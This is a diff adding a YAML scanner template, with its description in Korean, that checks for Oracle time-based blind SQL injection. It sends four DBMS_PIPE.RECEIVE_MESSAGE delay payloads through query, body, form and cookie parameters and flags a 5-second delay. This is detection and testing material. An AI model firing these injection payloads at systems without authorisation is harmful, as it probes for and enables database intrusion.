@@ -1,0 +1,24 @@
+id: sqli-oracle-time-blind
+
+info:
+  name: 'Oracle Time-Based Blind SQL Injection (DBMS_PIPE)'
+  severity: 'high'
+  description: |
+    Oracle DBMS_PIPE.RECEIVE_MESSAGE를 이용한 시간 지연 블라인드 SQLi 탐지.
+    에러 없이 5초 응답 지연으로 취약 여부 판단.
+
+definition:
+  method: ['GET', 'POST']
+  position: ['query', 'body', 'form_field', 'cookie']
+
+payloads:
+  - "' AND 1=DBMS_PIPE.RECEIVE_MESSAGE('x',5)--"
+  - "1 AND 1=DBMS_PIPE.RECEIVE_MESSAGE('x',5)--"
+  - "' AND 1=DECODE(1,1,DBMS_PIPE.RECEIVE_MESSAGE('x',5))--"
+  - "' AND CASE WHEN (1=1) THEN DBMS_PIPE.RECEIVE_MESSAGE('x',5) ELSE 1 END=1--"
+
+matchers-condition: or
+
+matchers:
+  - type: time
+    delay: 5
